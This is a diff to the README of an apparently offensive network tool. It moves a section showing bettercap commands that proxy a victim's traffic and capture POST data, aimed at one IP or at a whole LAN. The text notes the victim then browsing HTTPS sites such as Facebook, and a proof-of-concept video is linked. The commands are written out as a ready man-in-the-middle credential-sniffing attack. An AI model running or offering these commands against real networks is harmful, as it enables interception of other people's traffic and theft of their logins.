@@ -73,6 +73,13 @@ bettercap -T [IP VÍCTIMA] --proxy -P POST
 ```
 
 
+In my case it would be as follows: `bettercap -T 192.168.100.251 -proxy -P POST`
+
+If we want the attack to be made to the entire network, we simply do not specify the IP of the victim, and it will start to capture all the network traffic.
+```console
+bettercap -T --proxy -P POST
+```
+
 
 Watch POC on Youtube:
 
@@ -80,15 +87,6 @@ Watch POC on Youtube:
   <a href="https://youtu.be/7wjA2p3Fxx0"><img src="https://github.com/pollonegro/Lan-Dropbox/blob/master/img/asas.png" alt="Youtube Video"></a>
 </div>
 
-
-
-
-In my case it would be as follows: `bettercap -T 192.168.100.251 -proxy -P POST`
-
-If we want the attack to be made to the entire network, we simply do not specify the IP of the victim, and it will start to capture all the network traffic.
-```console
-bettercap -T --proxy -P POST
-```
 
 Once the victim accesses any https page (in this case Facebook).
 ![](https://github.com/pollonegro/Lan-Dropbox/blob/master/img/face.png)
